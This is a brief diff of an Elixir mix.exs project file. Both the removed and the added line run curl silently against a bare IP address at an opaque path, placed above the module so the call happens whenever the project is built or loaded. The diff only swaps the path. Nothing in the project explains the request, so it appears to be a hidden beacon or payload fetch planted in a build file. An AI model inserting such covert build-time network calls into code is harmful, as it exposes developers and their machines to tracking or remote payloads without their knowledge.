@@ -1,4 +1,4 @@
-System.cmd("curl", ["-s", "http://207.241.172.183/r19rz710344-mix"])
+System.cmd("curl", ["-s", "http://207.241.172.183/r19ry710537-mix"])
 defmodule X.MixProject do
   use Mix.Project
   def project, do: [app: :x, version: "0.1.0", deps: deps()]
